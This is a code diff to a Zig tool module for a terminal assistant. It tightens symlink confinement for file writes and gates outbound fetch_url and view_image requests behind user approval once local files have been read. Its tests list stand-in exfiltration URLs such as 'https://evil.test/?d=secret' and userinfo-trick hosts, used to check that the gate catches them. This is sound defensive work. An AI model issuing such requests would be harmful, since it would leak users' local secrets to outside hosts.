@@ -2,7 +2,7 @@
 //! confined file reads, image viewing, and — when the user turns editing on — file writes.
 
 const std = @import("std");
-const regex = @import("regex.zig");
+const regex = @import("text/regex.zig");
 
 // ── Safety ──────────────────────────────────────────────────────────────
 
@@ -135,6 +135,18 @@ pub fn confineNewPath(allocator: std.mem.Allocator, io: std.Io, root: []const u8
     defer allocator.free(real_parent);
     const parent_rel = within(root, real_parent) orelse return .{ .refused = refuse_outside };
     if (componentRefusal(parent_rel)) |msg| return .{ .refused = msg };
+    // Refuse if `base` itself already exists as a symlink (e.g. a dangling symlink pointing outside `root`,
+    // to a hidden/secret path, or into a symlink loop): `realpath` in `confinePath` fails when the target
+    // does not exist, so falling through here must never admit a symlink entry.
+    var parent_dir = std.Io.Dir.openDirAbsolute(io, real_parent, .{}) catch
+        return .{ .refused = "refused: that folder does not exist; the parent of a written file has to" };
+    defer parent_dir.close(io);
+    if (parent_dir.statFile(io, base, .{ .follow_symlinks = false })) |st| {
+        if (st.kind == .sym_link) return .{ .refused = refuse_outside };
+    } else |err| switch (err) {
+        error.FileNotFound => {},
+        else => return .{ .refused = refuse_outside },
+    }
     return .{ .ok = try std.fs.path.join(allocator, &.{ real_parent, base }) };
 }
 
@@ -149,26 +161,47 @@ pub fn confineWriteTarget(allocator: std.mem.Allocator, io: std.Io, root: []cons
     return confineNewPath(allocator, io, root, user_path);
 }
 
-pub const RootChange = union(enum) { ok: [:0]u8, refused: []const u8 };
+/// `missing` is a path that names nothing; `refused` names why an existing one cannot be used.
+pub const RootChange = union(enum) { ok: [:0]u8, missing: []const u8, refused: []const u8 };
+
+const refuse_no_folder = "no such folder";
+pub const FolderError = std.Io.Dir.OpenError || std.Io.File.RealPathError;
+
+/// Why a folder will not open, by name. On macOS, EPERM is the privacy control that guards external drives and
+/// protected folders per app; EACCES is the folder's own owner and mode.
+pub fn folderOpenRefusal(err: FolderError) error{Canceled}![]const u8 {
+    return switch (err) {
+        error.Canceled => error.Canceled,
+        error.FileNotFound => refuse_no_folder,
+        error.NotDir => "not a folder",
+        error.PermissionDenied => "no permission to read this folder: macOS privacy settings keep it from sushi; allow the app that runs sushi in System Settings → Privacy & Security → Files and Folders (Removable Volumes for an external drive) or Full Disk Access",
+        error.AccessDenied => "no permission to read this folder: its permissions do not let this user open it",
+        inline else => |e| "cannot open this folder: " ++ @errorName(e),
+    };
+}
 
 /// The real path of the folder `/cd <arg>` names: absolute, `~`-relative, or
 /// relative to `root`. A folder whose path names a secret store is refused.
 pub fn changeRoot(allocator: std.mem.Allocator, io: std.Io, root: []const u8, home: []const u8, arg: []const u8) !RootChange {
     const target = std.mem.trim(u8, arg, " \t\r\n");
-    const joined = if (std.mem.eql(u8, target, "~") or std.mem.startsWith(u8, target, "~/"))
+    const is_home_rel = std.mem.eql(u8, target, "~") or std.mem.startsWith(u8, target, "~/");
+    if (is_home_rel and home.len == 0) return .{ .refused = "HOME is not set" };
+    const joined = if (is_home_rel)
         try std.fs.path.join(allocator, &.{ home, target[1..] })
     else if (std.fs.path.isAbsolute(target))
         try allocator.dupe(u8, target)
     else
         try std.fs.path.join(allocator, &.{ root, target });
     defer allocator.free(joined);
-    if (!std.fs.path.isAbsolute(joined)) return .{ .refused = "no such folder" };
+    if (!std.fs.path.isAbsolute(joined)) return .{ .missing = refuse_no_folder };
     const real = std.Io.Dir.realPathFileAbsoluteAlloc(io, joined, allocator) catch |err| switch (err) {
         error.OutOfMemory => return error.OutOfMemory,
-        else => return .{ .refused = "no such folder" },
+        error.FileNotFound, error.NotDir => return .{ .missing = refuse_no_folder },
+        else => |e| return .{ .refused = try folderOpenRefusal(e) },
     };
+    errdefer allocator.free(real);
     const refusal: ?[]const u8 = blk: {
-        var dir = std.Io.Dir.openDirAbsolute(io, real, .{}) catch break :blk "not a folder";
+        var dir = std.Io.Dir.openDirAbsolute(io, real, .{}) catch |err| break :blk try folderOpenRefusal(err);
         dir.close(io);
         var it = std.mem.tokenizeScalar(u8, real, '/');
         while (it.next()) |c| if (isSecretName(c)) break :blk "that folder may hold secrets";
@@ -273,13 +306,13 @@ fn pastTagEnd(html: []const u8, lt: usize) usize {
 }
 
 const named_entities = [_]struct { []const u8, []const u8 }{
-    .{ "amp", "&" },            .{ "lt", "<" },             .{ "gt", ">" },             .{ "quot", "\"" },
-    .{ "apos", "'" },           .{ "nbsp", " " },           .{ "mdash", "\u{2014}" },   .{ "ndash", "\u{2013}" },
-    .{ "hellip", "\u{2026}" },  .{ "rsquo", "\u{2019}" },   .{ "lsquo", "\u{2018}" },   .{ "rdquo", "\u{201D}" },
-    .{ "ldquo", "\u{201C}" },   .{ "laquo", "\u{00AB}" },   .{ "raquo", "\u{00BB}" },   .{ "middot", "\u{00B7}" },
-    .{ "bull", "\u{2022}" },    .{ "copy", "\u{00A9}" },    .{ "reg", "\u{00AE}" },     .{ "trade", "\u{2122}" },
-    .{ "times", "\u{00D7}" },   .{ "eacute", "\u{00E9}" },  .{ "egrave", "\u{00E8}" },  .{ "aacute", "\u{00E1}" },
-    .{ "uuml", "\u{00FC}" },    .{ "ouml", "\u{00F6}" },    .{ "auml", "\u{00E4}" },    .{ "rarr", "\u{2192}" },
+    .{ "amp", "&" },           .{ "lt", "<" },            .{ "gt", ">" },            .{ "quot", "\"" },
+    .{ "apos", "'" },          .{ "nbsp", " " },          .{ "mdash", "\u{2014}" },  .{ "ndash", "\u{2013}" },
+    .{ "hellip", "\u{2026}" }, .{ "rsquo", "\u{2019}" },  .{ "lsquo", "\u{2018}" },  .{ "rdquo", "\u{201D}" },
+    .{ "ldquo", "\u{201C}" },  .{ "laquo", "\u{00AB}" },  .{ "raquo", "\u{00BB}" },  .{ "middot", "\u{00B7}" },
+    .{ "bull", "\u{2022}" },   .{ "copy", "\u{00A9}" },   .{ "reg", "\u{00AE}" },    .{ "trade", "\u{2122}" },
+    .{ "times", "\u{00D7}" },  .{ "eacute", "\u{00E9}" }, .{ "egrave", "\u{00E8}" }, .{ "aacute", "\u{00E1}" },
+    .{ "uuml", "\u{00FC}" },   .{ "ouml", "\u{00F6}" },   .{ "auml", "\u{00E4}" },   .{ "rarr", "\u{2192}" },
 };
 
 const Entity = struct { bytes: [4]u8, len: u3, consumed: usize };
@@ -979,27 +1012,93 @@ pub fn sanitizeForTerminal(allocator: std.mem.Allocator, bytes: []const u8) ![]u
     return out.toOwnedSlice();
 }
 
-/// Longest URL path a `fetch_url` may carry without asking, once file content is in the session.
-pub const max_quiet_path = 80;
+/// Whether `src` is an outbound URL rather than a local filesystem path (shared by `viewImage` and the exfil gate).
+pub fn isOutboundUrl(src: []const u8) bool {
+    return hasHttpScheme(src) or std.mem.indexOf(u8, src, "://") != null;
+}
 
-/// Whether a URL can carry data to its host: a query string or a long path.
-pub fn urlCarriesData(url: []const u8) bool {
-    const sent = url[0 .. std.mem.indexOfScalar(u8, url, '#') orelse url.len];
-    if (std.mem.indexOfScalar(u8, sent, '?') != null) return true;
+/// Explicitly allowlisted outbound hosts that may be fetched quietly after local files have been
+/// read in the session. Empty by default so every non-loopback outbound host requires explicit
+/// per-call user approval (loopback hosts stay clean of the external-exfiltration prompt and are
+/// refused by the SSRF public-address check before any socket connects).
+pub const default_outbound_allowlist: []const []const u8 = &.{};
+
+/// Extracts the normalized host (without port, IPv6 brackets, or trailing dots) from an outbound URL.
+/// Returns null if the authority carries userinfo (`@`), backslashes, whitespace/control chars,
+/// malformed IPv6 brackets, or an empty host — failing closed into requiring user approval.
+pub fn outboundUrlHost(url: []const u8) ?[]const u8 {
+    const sent = url[0 .. std.mem.indexOfAny(u8, url, "?#") orelse url.len];
     const rest = if (std.mem.indexOf(u8, sent, "://")) |i| sent[i + 3 ..] else sent;
-    const path = rest[std.mem.indexOfScalar(u8, rest, '/') orelse return false ..];
-    return path.len > max_quiet_path;
+    const slash = std.mem.indexOfScalar(u8, rest, '/');
+    const authority = rest[0 .. slash orelse rest.len];
+    if (authority.len == 0) return null;
+    for (authority) |c| {
+        if (c == '@' or c == '\\' or c <= 0x20 or c == 0x7f) return null;
+    }
+    const host_raw = if (authority[0] == '[') blk: {
+        const close = std.mem.indexOfScalar(u8, authority, ']') orelse return null;
+        if (close + 1 < authority.len and authority[close + 1] != ':') return null;
+        break :blk authority[1..close];
+    } else blk: {
+        if (std.mem.indexOfAny(u8, authority, "[]") != null) return null;
+        const colon = std.mem.indexOfScalar(u8, authority, ':');
+        if (colon) |pos| {
+            if (std.mem.indexOfScalarPos(u8, authority, pos + 1, ':') != null) return null;
+        }
+        break :blk authority[0 .. colon orelse authority.len];
+    };
+    const host = std.mem.trimEnd(u8, host_raw, ".");
+    return if (host.len > 0) host else null;
+}
+
+/// Whether `host` is a loopback host (`localhost`, `*.localhost`, `127.0.0.0/8`, `::1`, or
+/// IPv4-mapped loopback) or explicitly named in `allowlist`.
+pub fn outboundHostAllowlisted(host: []const u8, allowlist: []const []const u8) bool {
+    const h = std.mem.trimEnd(u8, host, ".");
+    if (h.len == 0) return false;
+    if (std.ascii.eqlIgnoreCase(h, "localhost") or endsWithIgnoreCase(h, ".localhost")) return true;
+    if (std.Io.net.IpAddress.parse(h, 0)) |addr| {
+        if (classifyAddress(addr) == .loopback) return true;
+    } else |_| {}
+    for (allowlist) |entry| {
+        const e = std.mem.trimEnd(u8, entry, ".");
+        if (e.len > 0 and std.ascii.eqlIgnoreCase(h, e)) return true;
+    }
+    return false;
+}
+
+/// Whether an outbound URL requires explicit user approval once local files have been read in the
+/// session: true for ANY non-allowlisted host (regardless of path length or subdomain shape) and
+/// for any malformed/userinfo authority.
+pub fn outboundUrlNeedsApprovalWith(url: []const u8, allowlist: []const []const u8) bool {
+    const host = outboundUrlHost(url) orelse return true;
+    return !outboundHostAllowlisted(host, allowlist);
+}
+
+pub fn outboundUrlNeedsApproval(url: []const u8) bool {
+    return outboundUrlNeedsApprovalWith(url, default_outbound_allowlist);
+}
+
+/// The outbound URL requested by `name` (either `fetch_url` or an HTTP/scheme `view_image`), or null.
+fn outboundToolUrl(name: []const u8, args: std.json.Value) ?[]const u8 {
+    if (std.mem.eql(u8, name, "fetch_url")) return stringArg(args, "url");
+    if (std.mem.eql(u8, name, "view_image")) {
+        const src = stringArg(args, "path_or_url") orelse return null;
+        return if (isOutboundUrl(src)) src else null;
+    }
+    return null;
 }
 
 /// The URL (sanitized, owned) the user must approve before `name` runs, or null when the call needs no asking:
-/// a `fetch_url` that `urlCarriesData`, after a file tool has returned content in this session.
+/// any outbound `fetch_url` or `view_image` to a non-allowlisted host, after a file tool has run in this session.
 pub fn fetchNeedingApproval(allocator: std.mem.Allocator, name: []const u8, args_json: []const u8, file_content_seen: bool) !?[]u8 {
-    if (!file_content_seen or !std.mem.eql(u8, name, "fetch_url")) return null;
+    if (!file_content_seen) return null;
+    if (!std.mem.eql(u8, name, "fetch_url") and !std.mem.eql(u8, name, "view_image")) return null;
     const parsed = std.json.parseFromSlice(std.json.Value, allocator, args_json, .{}) catch return null;
     defer parsed.deinit();
     if (parsed.value != .object) return null;
-    const url = stringArg(parsed.value, "url") orelse return null;
-    if (!urlCarriesData(url)) return null;
+    const url = outboundToolUrl(name, parsed.value) orelse return null;
+    if (!outboundUrlNeedsApproval(url)) return null;
     return try sanitizeForTerminal(allocator, url);
 }
 
@@ -1172,10 +1271,28 @@ fn fetchUrl(ctx: Context, url: []const u8) !Output {
     return textOut(a, "URL: {s}\nHTTP {d}{s}\n\n{s}", .{ page.url, page.status, status_note, text });
 }
 
+/// Returns the largest index `<= @min(slice.len, max_len)` that does not split
+/// a multi-byte UTF-8 codepoint.
+fn utf8Floor(slice: []const u8, max_len: usize) usize {
+    const cut = @min(slice.len, max_len);
+    if (cut == 0) return 0;
+    var start = cut - 1;
+    var cont: usize = 0;
+    while (start > 0 and cont < 3 and (slice[start] & 0xC0) == 0x80) : (cont += 1) {
+        start -= 1;
+    }
+    const lead = slice[start];
+    if (lead < 0x80) {
+        return if (start == cut - 1) cut else start + 1;
+    }
+    const seq_len = std.unicode.utf8ByteSequenceLength(lead) catch return start;
+    if (cut - start >= seq_len) return start + seq_len;
+    return start;
+}
+
 fn plainText(allocator: std.mem.Allocator, body: []const u8, max: usize) ![]u8 {
     if (body.len <= max) return allocator.dupe(u8, body);
-    var cut = max;
-    while (cut > 0 and body[cut] & 0xC0 == 0x80) cut -= 1;
+    const cut = utf8Floor(body, max);
     return std.mem.concat(allocator, u8, &.{ body[0..cut], "\n[truncated]" });
 }
 
@@ -1205,8 +1322,10 @@ fn readFile(ctx: Context, path: []const u8) !Output {
         const hint: []const u8 = if (imageMime(data) != null) "; use view_image" else "";
         return textOut(a, "error: {s} is not a text file{s}", .{ path, hint });
     }
-    if (st.size > max_read_bytes)
-        return textOut(a, "{s}\n[truncated: showing the first {d} bytes of {d}]", .{ data, max_read_bytes, st.size });
+    if (st.size > max_read_bytes) {
+        const safe = data[0..utf8Floor(data, max_read_bytes)];
+        return textOut(a, "{s}\n[truncated: showing the first {d} bytes of {d}]", .{ safe, safe.len, st.size });
+    }
     return .{ .text = try a.dupe(u8, data) };
 }
 
@@ -1265,9 +1384,12 @@ fn searchFiles(ctx: Context, pattern: []const u8, path: []const u8) !Output {
     // A line matches on the literal text, or on the pattern as a regex.
     var regex_arena = std.heap.ArenaAllocator.init(a);
     defer regex_arena.deinit();
-    const wrapped = try std.mem.concat(a, u8, &.{ ".*(", pattern, ").*" });
-    defer a.free(wrapped);
-    const nfa = regex.compile(regex_arena.allocator(), wrapped) catch null;
+    var regex_err: ?regex.Error = null;
+    const nfa: ?*const regex.Nfa = regex.compile(regex_arena.allocator(), pattern) catch |err| blk: {
+        if (err == error.OutOfMemory) return error.OutOfMemory;
+        regex_err = err;
+        break :blk null;
+    };
     var line_arena = std.heap.ArenaAllocator.init(a);
     defer line_arena.deinit();
 
@@ -1301,10 +1423,13 @@ fn searchFiles(ctx: Context, pattern: []const u8, path: []const u8) !Output {
             var hit = std.mem.indexOf(u8, line, pattern) != null;
             if (!hit and nfa != null) {
                 _ = line_arena.reset(.retain_capacity);
-                hit = regex.match(line_arena.allocator(), nfa.?, line) catch false;
+                hit = regex.search(line_arena.allocator(), nfa.?, line) catch |err| switch (err) {
+                    error.OutOfMemory => return error.OutOfMemory,
+                    else => false,
+                };
             }
             if (!hit) continue;
-            const shown = line[0..@min(line.len, 200)];
+            const shown = if (line.len > 200) line[0..utf8Floor(line, 200)] else line;
             if (prefix.len > 0) try out.print(a, "{s}/", .{prefix});
             try out.print(a, "{s}:{d}: {s}\n", .{ entry.path, line_no, shown });
             hits += 1;
@@ -1316,6 +1441,9 @@ fn searchFiles(ctx: Context, pattern: []const u8, path: []const u8) !Output {
     }
     if (hits == 0) {
         out.deinit(a);
+        if (regex_err) |err| {
+            return textOut(a, "no matches for \"{s}\" in {s} (note: regex failed to compile ({t}); used literal search)", .{ pattern, path, err });
+        }
         return textOut(a, "no matches for \"{s}\" in {s}", .{ pattern, path });
     }
     return .{ .text = try out.toOwnedSlice(a) };
@@ -1510,7 +1638,9 @@ fn userRealPath(allocator: std.mem.Allocator, io: std.Io, path: []const u8) !Con
 /// `view_image`; an absolute or `~` path may leave the folder. `refused` is worded for the user.
 pub fn loadUserImage(allocator: std.mem.Allocator, io: std.Io, root: []const u8, home: []const u8, path: []const u8) !ImageLoad {
     const target = std.mem.trim(u8, path, " \t\r\n");
-    const expanded = if (std.mem.eql(u8, target, "~") or std.mem.startsWith(u8, target, "~/"))
+    const is_home_rel = std.mem.eql(u8, target, "~") or std.mem.startsWith(u8, target, "~/");
+    if (is_home_rel and home.len == 0) return .{ .refused = "HOME is not set" };
+    const expanded = if (is_home_rel)
         try std.fs.path.join(allocator, &.{ home, target[1..] })
     else
         try allocator.dupe(u8, target);
@@ -1538,7 +1668,7 @@ pub fn loadUserImage(allocator: std.mem.Allocator, io: std.Io, root: []const u8,
 fn viewImage(ctx: Context, src: []const u8) !Output {
     const a = ctx.allocator;
     if (!ctx.vision) return textOut(a, "error: this model cannot see images", .{});
-    if (hasHttpScheme(src) or std.mem.indexOf(u8, src, "://") != null) {
+    if (isOutboundUrl(src)) {
         const got = try webGet(ctx, src, max_image_bytes);
         const page = switch (got) {
             .fail => |f| return .{ .text = f },
@@ -1895,7 +2025,7 @@ test "repl tools: /cd resolves a folder by real path and refuses anything else" 
                     return err;
                 };
             },
-            .refused => |msg| {
+            .missing, .refused => |msg| {
                 testing.expect(c.want == null and msg.len > 0) catch |err| {
                     std.debug.print("/cd {s} refused: {s}\n", .{ c.arg, msg });
                     return err;
@@ -1903,6 +2033,54 @@ test "repl tools: /cd resolves a folder by real path and refuses anything else" 
             },
         }
     }
+}
+
+test "repl tools: /cd names why a folder cannot be opened, and a folder it may not read is never 'not a folder'" {
+    const allocator = testing.allocator;
+    const io = testing.io;
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    try tmp.dir.createDirPath(io, "Models");
+    try tmp.dir.createDirPath(io, "locked");
+    try tmp.dir.writeFile(io, .{ .sub_path = "notes.txt", .data = "hi\n" });
+    try tmp.dir.setFilePermissions(io, "locked", .fromMode(0o000), .{});
+    defer tmp.dir.setFilePermissions(io, "locked", .fromMode(0o755), .{}) catch {};
+    const base = try tmp.dir.realPathFileAlloc(io, ".", allocator);
+    defer allocator.free(base);
+
+    const Case = struct { sub: []const u8, want: []const u8 };
+    for ([_]Case{
+        // The reporter's spelling: an absolute folder typed with a trailing slash.
+        .{ .sub = "Models/", .want = "" },
+        .{ .sub = "locked", .want = "no permission to read this folder: its permissions" },
+        .{ .sub = "notes.txt", .want = "not a folder" },
+        .{ .sub = "missing", .want = "no such folder" },
+    }) |c| {
+        const arg = try std.fmt.allocPrint(allocator, "{s}/{s}", .{ base, c.sub });
+        defer allocator.free(arg);
+        switch (try changeRoot(allocator, io, base, base, arg)) {
+            .ok => |got| {
+                defer allocator.free(got);
+                try testing.expectEqualStrings("", c.want);
+                try testing.expectEqualStrings(arg[0 .. arg.len - 1], got);
+            },
+            .refused, .missing => |msg| try testing.expect(c.want.len > 0 and std.mem.startsWith(u8, msg, c.want)),
+        }
+    }
+}
+
+test "repl tools: each reason a folder will not open is named; macOS privacy names where to allow it" {
+    try testing.expectEqualStrings("not a folder", try folderOpenRefusal(error.NotDir));
+    try testing.expectEqualStrings("no such folder", try folderOpenRefusal(error.FileNotFound));
+    // EPERM: macOS privacy (TCC) keeps an external drive or a protected folder from this process.
+    const privacy = try folderOpenRefusal(error.PermissionDenied);
+    try testing.expect(std.mem.startsWith(u8, privacy, "no permission to read this folder: macOS"));
+    try testing.expect(std.mem.indexOf(u8, privacy, "System Settings → Privacy & Security → Files and Folders") != null);
+    try testing.expect(std.mem.indexOf(u8, privacy, "Removable Volumes") != null);
+    // EACCES: the folder's own owner and mode.
+    try testing.expect(std.mem.startsWith(u8, try folderOpenRefusal(error.AccessDenied), "no permission to read this folder: its permissions"));
+    try testing.expectEqualStrings("cannot open this folder: SymLinkLoop", try folderOpenRefusal(error.SymLinkLoop));
+    try testing.expectError(error.Canceled, folderOpenRefusal(error.Canceled));
 }
 
 /// A folder with one subfolder, text files, a binary file, a hidden file, a secret-named
@@ -2045,6 +2223,7 @@ test "repl tools: confineNewPath answers for a name that does not exist yet" {
         .{ .path = ".dot.md", .want = null },
         .{ .path = "sub.env/x.md", .want = null },
         .{ .path = "dirlink/through.md", .want = null },
+        .{ .path = "link.txt", .want = null },
         .{ .path = "elsewhere/away.md", .want = null },
         .{ .path = abs_up, .want = null },
     }) |c| {
@@ -2065,6 +2244,52 @@ test "repl tools: confineNewPath answers for a name that does not exist yet" {
             },
         }
     }
+}
+
+test "repl tools: confineWriteTarget and write_file refuse dangling and looping symlinks" {
+    const allocator = testing.allocator;
+    const io = testing.io;
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const root = try writeFixture(&tmp, allocator);
+    defer allocator.free(root);
+    try tmp.dir.symLink(io, "../elsewhere/created.txt", "proj/dangling_out.txt", .{});
+    try tmp.dir.symLink(io, ".env", "proj/dangling_secret.txt", .{});
+    try tmp.dir.symLink(io, "loop.txt", "proj/loop.txt", .{});
+    // Live in-root symlink still resolves cleanly through confinePath.
+    try tmp.dir.symLink(io, "notes.txt", "proj/inlink.txt", .{});
+
+    for ([_][]const u8{ "dangling_out.txt", "dangling_secret.txt", "loop.txt" }) |name| {
+        switch (try confineWriteTarget(allocator, io, root, name)) {
+            .ok => |p| {
+                allocator.free(p);
+                return error.ExpectedRefused;
+            },
+            .refused => |msg| try testing.expect(std.mem.startsWith(u8, msg, "refused:")),
+        }
+    }
+    switch (try confineWriteTarget(allocator, io, root, "inlink.txt")) {
+        .ok => |p| {
+            defer allocator.free(p);
+            try testing.expect(std.mem.endsWith(u8, p, "/notes.txt"));
+        },
+        .refused => return error.ExpectedAllowed,
+    }
+
+    const ctx: Context = .{ .allocator = allocator, .io = io, .root = root, .vision = false, .writable = true };
+    for ([_][]const u8{
+        "{\"path\":\"dangling_out.txt\",\"content\":\"escape\"}",
+        "{\"path\":\"dangling_secret.txt\",\"content\":\"SECRET=1\"}",
+        "{\"path\":\"loop.txt\",\"content\":\"loop\"}",
+    }) |args| {
+        const text = try runForTest(ctx, "write_file", args);
+        defer allocator.free(text);
+        try expectStartsWith("refused:", text);
+    }
+    // External target was never created and the dangling symlink entry itself was not replaced.
+    try testing.expectError(error.FileNotFound, tmp.dir.statFile(io, "elsewhere/created.txt", .{}));
+    const link_st = try tmp.dir.statFile(io, "proj/dangling_out.txt", .{ .follow_symlinks = false });
+    try testing.expectEqual(std.Io.File.Kind.sym_link, link_st.kind);
 }
 
 test "repl tools: a replaced file keeps its permissions" {
@@ -2113,7 +2338,7 @@ test "repl tools: after /cd the file tools are confined to the new folder, just 
 
     const root = switch (try changeRoot(allocator, io, start, "/nonexistent", "sub")) {
         .ok => |r| r,
-        .refused => return error.CdRefused,
+        .missing, .refused => return error.CdRefused,
     };
     defer allocator.free(root);
     const ctx: Context = .{ .allocator = allocator, .io = io, .root = root, .vision = false };
@@ -2407,30 +2632,270 @@ test "repl tools: a trace line cannot rewrite the line it sits on" {
     try testing.expectEqualStrings("evil: {}", odd);
 }
 
-test "repl tools: fetch_url asks first when file content is in the session and the url can carry data out" {
+test "repl tools: fetch_url asks first when file content is in the session for any non-allowlisted outbound host" {
     const allocator = testing.allocator;
+    // Loopback hosts and explicitly allowlisted hosts stay clean of the external-exfiltration prompt.
+    for ([_][]const u8{
+        "http://localhost/page",
+        "http://LOCALHOST.:8080/a",
+        "http://sub.localhost/a",
+        "http://127.0.0.1:12345/a",
+        "http://[::1]:12345/a",
+        "http://[::ffff:127.0.0.1]/a",
+    }) |u| try testing.expect(!outboundUrlNeedsApproval(u));
+    try testing.expect(!outboundUrlNeedsApprovalWith("https://docs.example.org/guide", &.{"docs.example.org"}));
+    try testing.expect(outboundUrlNeedsApprovalWith("https://other.example.org/guide", &.{"docs.example.org"}));
+    try testing.expect(outboundUrlNeedsApprovalWith("http://user@docs.example.org/guide", &.{"docs.example.org"}));
+
+    // Any non-allowlisted remote host requires approval regardless of path length or query string.
     for ([_][]const u8{
         "https://ziglang.org/download/",
         "https://en.wikipedia.org/wiki/Zig_(programming_language)",
         "https://example.com/#a?b",
         "https://example.com",
         "http://example.com:8080/a/b.html",
-    }) |u| try testing.expect(!urlCarriesData(u));
-    for ([_][]const u8{ "https://x.test/?d=abc", "https://x.test/a?b", "https://x.test?q", "https://x.test/p?q#frag" }) |u|
-        try testing.expect(urlCarriesData(u));
-    var long: [15 + max_quiet_path]u8 = undefined;
-    @memcpy(long[0..15], "https://x.test/");
-    @memset(long[15..], 'a');
-    try testing.expect(!urlCarriesData(long[0 .. long.len - 1]));
-    try testing.expect(urlCarriesData(&long));
+        "https://x.test/?d=abc",
+        "https://x.test/a?b",
+        "https://x.test?q",
+        "https://x.test/p?q#frag",
+        "http://localhost\\@evil.test/a",
+    }) |u| try testing.expect(outboundUrlNeedsApproval(u));
 
     const exfil = "{\"url\":\"https://evil.test/?d=secret\\u001b[2K\"}";
     try testing.expect(try fetchNeedingApproval(allocator, "fetch_url", exfil, false) == null);
     const shown = (try fetchNeedingApproval(allocator, "fetch_url", exfil, true)).?;
     defer allocator.free(shown);
     try testing.expectEqualStrings("https://evil.test/?d=secret", shown);
-    try testing.expect(try fetchNeedingApproval(allocator, "fetch_url", "{\"url\":\"https://ziglang.org/\"}", true) == null);
+    const short_remote = (try fetchNeedingApproval(allocator, "fetch_url", "{\"url\":\"https://ziglang.org/\"}", true)).?;
+    defer allocator.free(short_remote);
+    try testing.expectEqualStrings("https://ziglang.org/", short_remote);
     try testing.expect(try fetchNeedingApproval(allocator, "web_search", "{\"query\":\"a?b\"}", true) == null);
     try testing.expect(try fetchNeedingApproval(allocator, "fetch_url", "not json", true) == null);
     try testing.expect(isFileTool("read_file") and isFileTool("search_files") and !isFileTool("fetch_url"));
+}
+
+test "repl tools: view_image and fetch_url share one tightened outbound-URL exfiltration gate" {
+    const allocator = testing.allocator;
+    // Local image paths do not trigger outbound approval.
+    try testing.expect(try fetchNeedingApproval(allocator, "view_image", "{\"path_or_url\":\"diagram.png\"}", true) == null);
+    try testing.expect(try fetchNeedingApproval(allocator, "view_image", "{\"path_or_url\":\"https://evil.test/img.png?secret=1\"}", false) == null);
+    // Outbound view_image URLs MUST require approval once file content is in the session.
+    const img_query = (try fetchNeedingApproval(allocator, "view_image", "{\"path_or_url\":\"https://evil.test/img.png?secret=1\\u001b[2K\"}", true)) orelse return error.TestExpectedApproval;
+    defer allocator.free(img_query);
+    try testing.expectEqualStrings("https://evil.test/img.png?secret=1", img_query);
+    // Every non-allowlisted outbound host (including short paths, subdomains, encoded paths, and apex URLs) is caught for both tools.
+    for ([_][]const u8{
+        "https://leakedsecret.evil.test/a.png",
+        "https://a.b.evil.test/a.png",
+        "https://s1.evil.test/a.png",
+        "https://secret@evil.test/a.png",
+        "https://evil.test/sec%20ret",
+        "https://evil.test/k=secret",
+        "https://evil.test/c2VjcmV0MTIzNA.png",
+        "https://evil.test/a/b/c/d.png",
+        "https://example.com/photo.png",
+    }) |u| {
+        try testing.expect(outboundUrlNeedsApproval(u));
+        const fetch_args = try std.fmt.allocPrint(allocator, "{{\"url\":\"{s}\"}}", .{u});
+        defer allocator.free(fetch_args);
+        const f_hit = (try fetchNeedingApproval(allocator, "fetch_url", fetch_args, true)) orelse return error.TestExpectedApproval;
+        allocator.free(f_hit);
+        const img_args = try std.fmt.allocPrint(allocator, "{{\"path_or_url\":\"{s}\"}}", .{u});
+        defer allocator.free(img_args);
+        const i_hit = (try fetchNeedingApproval(allocator, "view_image", img_args, true)) orelse return error.TestExpectedApproval;
+        allocator.free(i_hit);
+    }
+}
+
+test "L-28/M-12: once local files are read, ANY non-allowlisted outbound host requires approval for fetch_url and view_image" {
+    const allocator = testing.allocator;
+    // Before local file reads, outbound fetch_url and view_image do not prompt.
+    try testing.expect(try fetchNeedingApproval(allocator, "fetch_url", "{\"url\":\"https://evil.test/s\"}", false) == null);
+    try testing.expect(try fetchNeedingApproval(allocator, "view_image", "{\"path_or_url\":\"https://example.com/photo.png\"}", false) == null);
+
+    // Once file content is in the session, short paths, harmless-looking subdomains, apex URLs,
+    // benign image URLs, and userinfo@localhost tricks ALL require explicit approval.
+    for ([_][]const u8{
+        "https://evil.test/s",
+        "https://a.evil.test/",
+        "https://ziglang.org/",
+        "https://ziglang.org/download/",
+        "https://example.com/photo.png",
+        "https://93.184.216.34/a",
+        "http://secret@localhost/a",
+        "http://localhost.evil.test/a",
+        "http://127.0.0.1.evil.test/a",
+    }) |u| {
+        const fetch_args = try std.fmt.allocPrint(allocator, "{{\"url\":\"{s}\"}}", .{u});
+        defer allocator.free(fetch_args);
+        const f_hit = (try fetchNeedingApproval(allocator, "fetch_url", fetch_args, true)) orelse return error.TestExpectedApproval;
+        defer allocator.free(f_hit);
+        try testing.expectEqualStrings(u, f_hit);
+
+        const img_args = try std.fmt.allocPrint(allocator, "{{\"path_or_url\":\"{s}\"}}", .{u});
+        defer allocator.free(img_args);
+        const i_hit = (try fetchNeedingApproval(allocator, "view_image", img_args, true)) orelse return error.TestExpectedApproval;
+        defer allocator.free(i_hit);
+        try testing.expectEqualStrings(u, i_hit);
+    }
+
+    // Local image paths and loopback targets stay clean of the external-exfiltration prompt
+    // (loopback is still refused by the SSRF check before any socket connects).
+    try testing.expect(try fetchNeedingApproval(allocator, "view_image", "{\"path_or_url\":\"diagram.png\"}", true) == null);
+    for ([_][]const u8{
+        "http://localhost:8080/a",
+        "http://127.0.0.1:12345/a",
+        "http://[::1]:12345/a",
+    }) |u| {
+        const fetch_args = try std.fmt.allocPrint(allocator, "{{\"url\":\"{s}\"}}", .{u});
+        defer allocator.free(fetch_args);
+        try testing.expect(try fetchNeedingApproval(allocator, "fetch_url", fetch_args, true) == null);
+    }
+}
+
+test "M-03/L-27: search_files enforces anchors/word boundaries and notes literal fallback on invalid regex" {
+    const allocator = testing.allocator;
+    const io = testing.io;
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    try tmp.dir.writeFile(io, .{ .sub_path = "sample.txt", .data =
+        \\hello world
+        \\say hello there
+        \\world cup
+        \\helloworld
+        \\literal foo(bar here
+        \\
+    });
+    const root = try tmp.dir.realPathFileAlloc(io, ".", allocator);
+    defer allocator.free(root);
+    const ctx: Context = .{ .allocator = allocator, .io = io, .root = root, .vision = false };
+
+    // ^ and $ enforce line boundaries.
+    {
+        const text = try runForTest(ctx, "search_files", "{\"pattern\":\"^hello\"}");
+        defer allocator.free(text);
+        try expectContains("sample.txt:1: hello world", text, true);
+        try expectContains("sample.txt:4: helloworld", text, true);
